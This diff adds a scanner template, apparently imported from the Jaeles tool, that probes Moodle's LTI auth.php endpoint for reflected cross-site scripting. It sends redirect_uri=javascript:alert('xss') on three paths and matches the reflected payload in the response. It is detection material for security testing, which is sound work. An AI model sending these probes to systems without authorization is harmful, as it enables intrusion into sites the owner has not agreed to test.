@@ -1,0 +1,29 @@
+id: jaeles-moodle-auth-xss
+name: Moodle Auth XSS
+severity: medium
+tags:
+- common
+- xss
+- jaeles
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - /mod/lti/auth.php?redirect_uri=javascript:alert('xss')
+  - /moodle/mod/lti/auth.php?redirect_uri=javascript:alert('xss')
+  - /course/mod/lti/auth.php?redirect_uri=javascript:alert('xss')
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55.0
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - (contains(header, "document.ltiAuthForm") || contains(body, "document.ltiAuthForm"))
+  - type: dsl
+    dsl:
+    - (contains(header, "javascript:alert('xss')") || contains(body, "javascript:alert('xss')"))
